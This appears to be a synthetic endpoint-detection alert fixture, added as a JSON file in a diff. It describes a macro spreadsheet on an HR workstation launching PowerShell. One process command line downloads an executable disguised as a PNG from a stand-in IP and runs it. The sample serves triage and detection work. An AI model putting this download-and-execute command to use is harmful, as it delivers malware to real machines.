@@ -1,0 +1,46 @@
+{
+ "alert_id": "HOLD3-05",
+ "title": "Spreadsheet followed by PowerShell network activity",
+ "source": "EDR",
+ "host": "WS-HR-27",
+ "description": "A workbook from email was opened, then PowerShell ran.",
+ "process_events": [
+  {
+   "timestamp": "2026-11-10T14:00:00Z",
+   "pid": 2000,
+   "ppid": 640,
+   "image": "C:\\Windows\\explorer.exe",
+   "command_line": "C:\\Windows\\Explorer.EXE",
+   "user": "CORP\\swhite"
+  },
+  {
+   "timestamp": "2026-11-10T14:00:06Z",
+   "pid": 4300,
+   "ppid": 2000,
+   "image": "C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE",
+   "command_line": "EXCEL.EXE \"C:\\Users\\swhite\\Downloads\\Q4_bonus_review.xlsm\"",
+   "user": "CORP\\swhite"
+  },
+  {
+   "timestamp": "2026-11-10T14:00:40Z",
+   "pid": 4310,
+   "ppid": 4300,
+   "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+   "command_line": "powershell.exe -NoP -c \"IWR http://203.0.113.91/c.png -OutFile $env:TEMP\\c.exe; Start-Process $env:TEMP\\c.exe\"",
+   "user": "CORP\\swhite"
+  }
+ ],
+ "network_connections": [
+  {
+   "timestamp": "2026-11-10T14:00:42Z",
+   "pid": 4310,
+   "src_ip": "10.20.8.27",
+   "dst_ip": "203.0.113.91",
+   "dst_port": 80,
+   "protocol": "tcp",
+   "bytes_out": 420,
+   "bytes_in": 183000,
+   "domain": null
+  }
+ ]
+}
